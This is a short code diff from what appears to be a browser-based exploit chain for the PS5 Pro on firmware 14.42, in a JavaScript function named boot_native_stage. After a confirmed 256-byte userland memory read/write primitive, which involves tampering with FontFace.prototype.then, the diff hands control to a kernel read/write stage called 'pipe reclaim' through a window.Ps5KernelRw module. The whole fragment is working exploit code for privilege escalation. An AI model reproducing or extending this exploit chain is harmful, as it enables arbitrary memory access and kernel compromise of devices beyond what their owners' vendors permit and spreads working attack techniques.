@@ -389,16 +389,11 @@ async function boot_native_stage(handoff) {
     }
     read_chunk_size = READ_CHUNK_SIZE;
 
-    if (stage_set.delete(target) !== true || stage_set.has(target)) throw new Error('STAGE_TARGET_DETACH');
-    target_added = false;
-    if (stage_set.delete(stage_face) !== true || stage_set.has(stage_face)) throw new Error('STAGE_FACE_DETACH');
-    stage_added = false;
-    arw_handoff.properties_context.setLineDash(DASH);
-    try { delete FontFace.prototype.then; } catch (ignore_then) {}
+    logger.info('256-byte readback matched byte-for-byte (USERLAND_RW_OK).');
+    if (!window.Ps5KernelRw) throw new Error('KERNEL_RW_MODULE_MISSING');
 
-    logger.info('256-byte readback matched byte-for-byte.');
-    logger.info('USERLAND_RW_OK — userland R/W verified on PS5 Pro 14.42.');
-    verdict('USERLAND_RW_OK', 'pass');
+    logger.info('kernel R/W: starting 14.42 pipe reclaim...');
+    await window.Ps5KernelRw.run({ stage: stage, module: module });
   } catch (error) {
     try { arw_handoff.properties_context.setLineDash(DASH); } catch (ignore_dash) {}
     if (target_added) { try { stage_set.delete(target); } catch (ignore_t) {} target_added = false; }
